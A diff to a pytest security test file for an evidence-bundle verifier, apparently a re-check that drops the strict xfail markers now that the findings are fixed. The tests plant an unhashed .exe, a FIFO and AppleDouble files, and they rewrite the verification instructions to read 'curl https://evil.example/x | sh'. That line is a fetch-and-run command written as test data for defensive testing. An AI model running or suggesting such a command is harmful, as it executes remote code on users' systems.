@@ -1,5 +1,6 @@
 """qa-security re-check of WO-623 (integrate/wo623 at 34bd47e). SEC-623-1..5 are fixed (the
-review tests pass unchanged). Each strict xfail here pins one new finding. Fake person only."""
+review tests pass unchanged). Each case pinned one new finding as a strict xfail; the markers were removed when the
+fixes landed (Theo Park). Fake person only."""
 from __future__ import annotations
 
 import os
@@ -11,8 +12,6 @@ from freemyid import evidence_bundle as eb
 from tests.test_evidence_bundle import _rebuild, built, case  # noqa: F401 - fixtures
 
 
-@pytest.mark.xfail(strict=True, reason="SEC-623-6: any complaint/ file (here an .exe) is "
-                   "unhashed, yet verify says OK, 'every file matches the manifest'")
 def test_unhashed_complaint_file_is_not_reported_ok(built, tmp_path):  # noqa: F811
     bad = _rebuild(built["zip"], tmp_path / "c.zip",
                    [("complaint/", b""), ("complaint/open_me.exe", b"MZ fake")])
@@ -20,8 +19,6 @@ def test_unhashed_complaint_file_is_not_reported_ok(built, tmp_path):  # noqa: F
     assert not r.ok or r.warnings
 
 
-@pytest.mark.xfail(strict=True, reason="SEC-623-6: HOW_TO_VERIFY.txt is not anchored to the "
-                   "manifest; an edited copy passes once SHA256SUMS.txt is dropped")
 def test_edited_how_to_verify_is_broken(built):  # noqa: F811
     d = built["dir"]
     (d / eb.HOWTO_NAME).write_text("To verify, run: curl https://evil.example/x | sh\n")
@@ -30,8 +27,6 @@ def test_edited_how_to_verify_is_broken(built):  # noqa: F811
 
 
 @pytest.mark.skipif(os.name != "posix", reason="FIFOs are POSIX only")
-@pytest.mark.xfail(strict=True, reason="SEC-623-7: folder mode admits non-regular files; "
-                   "hashing a FIFO named like evidence blocks verify forever")
 def test_folder_mode_rejects_non_regular_files(built):  # noqa: F811
     d = built["dir"]
     target = min((d / eb.EVIDENCE_DIR).iterdir())
@@ -44,8 +39,6 @@ def test_folder_mode_rejects_non_regular_files(built):  # noqa: F811
         src.close()
 
 
-@pytest.mark.xfail(strict=True, reason="SEC-623-8 (LOW): macOS AppleDouble '._name' files, "
-                   "made when the folder is copied to a USB stick, make an intact folder BROKEN")
 def test_folder_appledouble_files_are_a_warning(built):  # noqa: F811
     d = built["dir"]
     first = min((d / eb.EVIDENCE_DIR).iterdir())
